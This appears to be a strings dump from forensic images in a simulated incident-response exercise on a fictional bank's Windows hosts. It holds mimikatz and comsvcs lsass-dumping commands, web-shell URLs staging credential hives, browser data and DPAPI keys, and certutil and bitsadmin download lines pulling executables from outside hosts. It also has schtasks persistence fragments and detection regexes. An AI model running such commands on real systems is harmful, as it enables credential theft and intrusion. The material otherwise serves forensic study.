+      2 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:21:23Z"}
+      2 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T00:31:19Z"}
+      2 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control aft
+      2 {"level":"info","msg":"Receiver C.ba9504b405384d55: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 585.4
+      2 {"level":"info","msg":"Receiver C.ba9504b405384d55: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 530.8
+      2 {"level":"info","msg":"Receiver C.ba9504b405384d55: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T02:24:42Z"}
+      2 L+ & C:\Temp\mkx.exe "privilege::debug" "sekurlsa::minidump C:\Temp\loot ...
+      2 L9":41797787255.999911
+      2 Kifycmdline"""%comspec%""/cbitsadmin/complete\"\"&start\"\"\"%tmp%\tmp
+      2 KeylogclipReadenablePrivstopSvcQuietpostJSONKeypowershell-NoProfile--<REDACTED-B64>
+      2 KD216723889451025036
+      2 !#KCRC:Rubeus.2
+      2 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\
+      2  .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      2 .js;schtasks/delete/tn"+
+      2 @.js';schtasks/delete/f/tn
+      2 .js');schtasks/create/scminute/f/mo1/tr([system.text.encoding]::utf8.getstring($
+      2 .js');schtasks/create/scminute/f/mo1/tr([system.text.encoding]::utf8.get
+      2 .js');schtasks/create
+      2 .js"https://livingthemiraculouslife.com/assets/js/rosellateknp.php"&schtasks/	
+      2 JhnamStealer.datschtasks /delete /f /tn "JhnamSystemdism /online /enable-feature /
+      2 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttp
+      2 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fB
+      2 (?i)(procdump|comsvcs\.dll|MiniDumpWriteDump).*lsass
+      2 (ipconfig|curl|ping|wget|bitsadmin|certutil|schtasks|mshta|rundll32|regsvr32|msbuild|installutil|msiexec|sqltoolsps)
+      2 `"Invoke-WebRequest -Uri '
+      2 );invoke-mimikatz-dumpcreds
+      2 (?i)(?:node(?:\.exe)?\s+-e\s*(?:\\+)?['"]?.{50,}|(?:/usr/bin/|/bin/)?(?:sh|bash)\s+-c\s*(?!.*yarn\.lock).*|curl\s*.*|wget\s*.*|certutil\s*.*|powershell\s*.*|cmd(?:\.exe)?\s+/c\s*.*)
+      2 ;Ic= Shell("cmd /c certutil.exe -urlcache -split -f ""https://greenlabeg.com/Axwyhnscm.com".exe.exe && Ssrstibsygzobjvijcdu.exe.exe", vbHide)V
+      2 I9)endifrunwait(@comspec&"/c"&"schtasks.exe/create/xml"""&@tempdir&"\"&$xml
+      2 I364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672
+      2 https://velociraptor-client.agenticir.si/control
+      2 https://velociraptor-client.agenticir.si/
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__MK_4d378065-1562-4c6a-a034-8a18041cd0b6
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__MK_328e954b-84d7-4ffd-99b5-e9d15589df6b
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__MK_101ce2a0-d8c7-4f46-990a-09ff6a44e728
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__tk2.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__lg2.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__mimi__cloudap.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__hives__SECURITY.hiv
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__hives__SAM.hiv
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__C:__Temp__loot__ws02__mimi__tk2.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__C:__Temp__loot__ws02__mimi__tickets.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__C:__Temp__loot__ws02__mimi__lsass.dmp
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__C:__Temp__loot__ws02__mimi__lg2.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci240_ws02__C:__Temp__loot__ws02__mimi__cache.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultUnlocked.svg
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultIntro.svg
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__OneDriveLocal__26.213.1101.0009__images__darkTheme__vaultIntro.svg
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__OneDriveLocal__26.213.1101.0009__images__darkTheme__vaultFull.svg
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__mimi__tk2.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__mimi__logon.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__mimi__lg2.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__mimi__cache.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Roaming_Microsoft_Windows_Recent_AutomaticDestinations__f01b4d95cf55d32a.automaticDestinations-ms
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Roaming_Microsoft_Windows_Recent_AutomaticDestinations__a61657a5e5dfbdc.automaticDestinations-ms
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Roaming_Microsoft_Windows_Recent_AutomaticDestinations__5a2098e080cf7ac4.automaticDestinations-ms
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__PreSignInSettingsConfig.json
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__UXDatabase.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SyncEngineDatabase.db-wal
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SyncEngineDatabase.db-shm
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SyncEngineDatabase.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SurveyManagerState.json
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SettingsDatabase.db-wal
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SettingsDatabase.db-shm
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SettingsDatabase.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SafeDelete.db-wal
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__SafeDelete.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__OCSI.db-wal
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__OCSI.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__logUploaderSettings_temp.ini
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__logUploaderSettings.ini
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__global.ini
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__ECSConfig.json
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__CxP.db-wal
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__CxP.db-shm
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__CxP.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__OD4UpdateRingSettingsCompactCache.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__ECSConfig.json
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__CxP.db-wal
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__CxP.db-shm
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__CxP.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Roaming__Microsoft__Protect__S-1-5-21-2125119760-3374649821-188723107-1114__Preferred
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Roaming__Microsoft__Protect__S-1-5-21-2125119760-3374649821-188723107-1114__BK-MIZAN
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Roaming__Microsoft__Protect__S-1-5-21-2125119760-3374649821-188723107-1114__94a60570-4ab9-4cb4-bbf3-977550a5fda5
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Roaming__Microsoft__Protect__CREDHIST
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__OneDrive__settings__Personal__SettingsDatabase.db
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__OneDrive__settings__Personal__global.ini
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__OneDrive__settings__Personal__ECSConfig.json
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Edge__User_Data__Local_State
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Preferences
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Network__Cookies
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Login_Data
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__History
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__AppData__Local__Microsoft__Credentials__DFBE70A7E5CC19A398EBF1B96859CE5D
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultUnlocked.svg
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultIntro.svg
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_mimi__logon.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_mimi__cloudap.txt
+      2 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5C
+      2 &H.run"cmd/cbitsadmin"
+      2 HOST1:94.156.69.<REDACTED-B64>.exe -w,
+      2 HMiniDumpWithFullMem
+      2 HFromBase64String
+      2 hDotNetCode!FromBase64String6I
+      2 \harddiskvolumeshadowcopy.+\certutil.exe$
+      2 h458199112,"rss":125509632},
+      2 Gschtasks
+      2 gr= Shell("cmd /c certutil.exe -urlcache -split -f ""http://doxiting.co.za/wp/wp-c
+      2 ,gpo_schtasks
+      2 GET /uploads/kyc/CUS-777777/mk.exe HTTP/1.1
+      2 G64329911-4150717405-3056445719-2033109410-984633417-3778061428-336520967
+      2 \\fs01\Treasury\Settlements\SETTLE-20261206-2115.csv
+      2 fs01/Treasury/Correspondent_Bank_Limits_2026.pdf
+      2 \\fs01\Treasury&
+      2 ::FromBase64String%s*%(%s*["']%$%{([%w_]+)%}["']%s*%)
+      2 FromBase64StringSleep
+      2 <FromBase64Stringn
+      2 @.FromBase64StringI
+      2 %:%:FromBase64String%(%'
+      2 FLShell ("cmd /c certutil.exe -decodehex %temp%\wmic path win32_process call create %temp%\Trojan:O97M/Schla.A!MTB
+      2 FLShell ("cmd /c certutil.exe -decodehex %temp%\wmic path win32_m
+      2 F//deutz-diagnose.de/zz9911b/
+      2 F("cmd /c certutil.exe -urlcache -split -f ""https://amcoretrust.com/
+      2 f!certutil.exe
+      2 Failed to call MiniDumpWriteDump: 
+      2 FAgithub.com/jpillora/chiselgithub.com/jpillora/backoffgithub.com/tomasen/realipgithub.com/jpillora/requestlog!#HSTR:Trojan:MSIL/AgentTesla.AMMJO0086!MTB
+      2 F879911\
+      2 f!2ac99114_video.scale-100._8dca515bb8429996m
+      2 F0E894FA5A99110F9419F11C
+      2 "%~f0">"%df%"certutil
+      2 F0391B99911B7FE9B17
+      2 .exefile.schtasksz/createz/sconstartz
+      2 ).exec(powerrange & "hell -w " & protei & "den Invoke-WebRequest -Uri
+      2           Example: "root/cimv2/Win32_Process"
+      2           Example: "Microsoft.Management.Infrastructure.CimInstance#Win32_Process"
+      2 eNJServer.exeDownloadStringN
+      2 |END <<<--restore-hostsschtasks /
+      2  eexec("certutil-split-f/urlcachehttps://raw.githubusercontent.com/
+      2 ed to https://velociraptor-client.agenticir.si/control
+      2 edschtasks /c
+      2 ed=falseattributevb_customizable=trueprivatesubworkbook_open()pid=shell("cmd/ccertutil.exe-urlcache-split-f""http://192.3.194.246/ecs.exe
+      2 <DownloadStringTaskAsync>b__219_2
+      2 DownloadStringTaskAsync
+      2 DownloadStringCompletedEventArgs
+      2 DownloadStringAsyncCallback
+      2 DownloadStringAsync
+      2 \documents\rclone.exe
+      2 D/MiniDumpWriteDump6
+      2 DLschtasks /delete /tn2l
+      2 Dhttps://medium.com/blue-team/preventing-mimikatz-attacks-ed283e7ebdd5
+      2 d.exe/cbitsadmin/transferjobqlt
+      2 d.exe/cbitsadmin/transfer
+      2 ?DecodeFromBase64String@Cryptography@NativeHost@Microsoft@@YA?AV?$vector@EV?$allocator@E@std@@@std@@V?$basic_string_view@_WU?$char_traits@_W@std@@@5@@Z
+      2 Dcertutil
+      2 D137768809911095905
+      2 D10.2242899118511279.
+      2 = "C:\Windows\System32\rundll32.exe " & Environ("TEMP") & "\powershdll.dll,main= Environ("TEMP") & "\powershdll.dll"{ Invoke-WebRequest -useb http://
+      2 CUS-101218,Maryam Brown,maryam.brown14@example.net,+971 55 555 9843,1966-09-09,United Arab Emirates,784-1985-6357257-8,2027-11-03,N8045900,Housekeeper,Domestic employer,22000,"Flat 441, Al Nahda, Sharjah",REJECTED,LOW,AE460995991158474268536,9531,Mass,Y,73220.59
+      2 \CurrentVersion\Runschtasks/create
+      2 + & C:\Temp\mkx.exe "privilege::debug" "sekurlsa::minidump
+      2 + & C:\Temp\mk.exe "privilege::debug" "sekurlsa::tickets /export" "exit ...
+      2 + & C:\Temp\mk.exe "privilege::debug" "lsadump::cache" "exit" 2>&1 | Ou ...
+      2  & C:\Temp\mk2.exe "privilege::debug" "sekurlsa::tickets /export" "exi ...
+      2 /c schtasks /create /sc onstart /tn "
+      2 /c schtasks /create /sc onlogon /tn/
+      2 contentionsinuse_<REDACTED-B64>-512/224SHA-512/256BLAKE2s-256BLAKE2b-256BLAKE2b-384BLAKE2b-512statefulsetrolebindingclusterrolekube-<REDACTED-B64>:SecretName:ObjectMeta:SecretFile:SignerName:Conditions:v1.ListMeta&ConfigMap{BinaryData:VolumeMount&Container{WorkingDir:Terminated:FinishedAt:StopSignal:&Endpoints{FileKeyRef:EventSourceEventSeries&EventList{TargetWWNs:VolumeName:Repository:IntOrString
+      2 Connection Info04b405384d55: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      2 <Connected to https://velociraptor-client.agenticir.si/control-T.I
+      2 comsvcs.dll, MiniDump $p $M\lsass.dmp full" 2>&1
+      2 comsvcs.dll, MiniDump $p "$M\lsass.d ...
+      2 CommonInit(): MiniDump failed to initialize
+      2 & cmd.exe /c "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $p $M\lsass.dmp full" 2>&1 | Out-String
+      2 chisel	
+      2 C{fc1139911afe6c0b1
+      2 certutil -urlcache -split -f http
+      2 "certutil-urlcache-split-f
+      2 certutil-urlcachen
+      2 certutil -urlcache
+      2 certutili
+      2 certutil -hashfilec
+      2 &certutil-f-decode
+      2 certutil -f -decode 
+      2 !&&certutil-f-deco
+      2 certutil.exe -decode
+      2 certutil.exe&$
+      2 %"certutil-decode"
+      2  &&certutil-decode
+      2 certutil -decode
+      2  certutil
+      2 CD_<REDACTED-B64>.653.1637588358.261
+      2 CD_<REDACTED-B64>.2757.1698525132.954
+      2 CD_<REDACTED-B64>.2691.3259528941.1579
+      2 CD_<REDACTED-B64>.2672.1999115090.226
+      2 /ccertutil-urlcache-split-fhttps://
+      2 ccertutil/""ur""lcache-split-fht^tp://proxy6.zone/
+      2 /cbitsadmin/transfers/
+      2 /C bitsadmin /transfer myDownload /Download /Priority HIGH http://
+      2 /c bitsadmin /transfer job_%x /download /priority normal-urlcache -split -f "%s" "%s2
+      2 cattributevb_customizable=trueprivatesubworkbook_open()pid=shell("cmd/ccertutil.exe-urlcache-split-f"
+      2 c534991199f5e45J>re
+      2 Buttons /t REG_SZ /d  /fschtasks /create /f /sc onlogon /rl highest /tn "" /tr '""'
+      2 bitsadmin /transfer "%s" %s %sb
+      2 bitsadmin /transfer myjob /download /priority high http://92.63.197.60/vnc.exe %temp%\
+      2 &&bitsadmin/transfermdj/download/priorityforeground
+      2 bitsadmin /transfer 
+      2 bitsadmin /transfer
+      2  \""&bitsadmin/resume"""
+      2 bitsadmin.exe /transfer
+      2 bitsadmin /create adobe_upd
+      2 BBDB8353F42BCC39911D14CCC
+      2 ":{"batch_read_period":{"histogram":{"count":180,"max":608280760300,"mean":38751409953.888885,"median":1025044900,"min":28124400,"p75":6008772250,"p95":330929536124.99976,"p99":606627975145,"p999>
+      2 B7ABA099117988814FAA144EAFE725C2
+      2 B684C95BF8661E{99111
+      2 b%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__OD4UpdateRingSettingsCompactCache.txt HTTP/1.1
+      2 AwSetMiniDumpOnlyForProcess
+      2 AwSetMiniDumpOnlyForDirectory
+      2 AwSetMiniDumpOnly
+      2 auto __cdecl winrt::impl::consume_Windows_Security_Cryptography_ICryptographicBufferStatics<struct winrt::Windows::Security::Cryptography::ICryptographicBufferStatics>::DecodeFromBase64String(const struct winrt::param::hstring &) const
+      2 a=%tmp%\%random:~0,3%.exe&setn=net&schtasks/i&p/sc!h!/tn%date:
+      2 ANY,rclone,rclonIbTRsync for cloud storag.#
+      2 ANY,ProcDump,procdump6
+      2 ANY,mimikatz
+      2 amd64_a353ae2d597b88dcbfcf7523def2b606_31bf3856ad364e35_none_dc3e8d95a5899112
+      2 A,c"bitsadmin/
+      2 : a16d4e33-c806-4a17-bee4-15f373991198
+      2 a$bitsadmin/
+      2 99911114.com
+      2 9911ece35_
+      2 9911B106DF9
+      2 9911275I"msacm32.drv.
+      2 9911$29
+      2 92112101101101046099111109"), Truekokokasd uM
+      2 90E99111F4BFC15
+      2 8 ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+      2 8|6b0bb4146c7fdefafb9911c899db65c5
+      2 8616ec07102501667
+      2 7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"resource":{"service.instance.id":"2ba93ff4-2a00-443c-9b7b-44121d446a71","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"service.name":"filebeat","monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":27708,"even
+      2 7F99598F-B2C1-4371-9911-63DEE13B9EB1
+      2 6F0D4AE0FE9911DC6B01DB985513B88B
+      2 6cmd /c certutil.exe -urlcache -split -f ""http://20.40.97.94/t7b/loader/up+
+      2 6b0bb4146c7fdefafb9911c899db65c5
+      2 66A19911B
+      2 62635C381D62BF6E7699110C75B3A2
+      2 4s/kube-system/
+      2 ,4(certutil-f-
+      2 499114.com
+      2 47FED854670p"	49911748T
+      2 '45AA5AX!991112C232E5E604D20CD2FC
+      2 3@/delete&schtasks/)
+      2 3("cmd /c certutil.exe -urlcache -split -f ""http://gregorypercivalG
+      2 36D799115F25455CB7905917A
+      2 {34c10250-4e26-4950-924d-c2d3651ca94f}
+      2 34c10250-4e26
+      2 33499115
+      2 32\comsvcs.dll,minidump
+      2 @32\bitsadmin.exe""r
+      2 2("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordap
+      2 	@21141051991130102
+      2 208991195rx
+      2 208991195
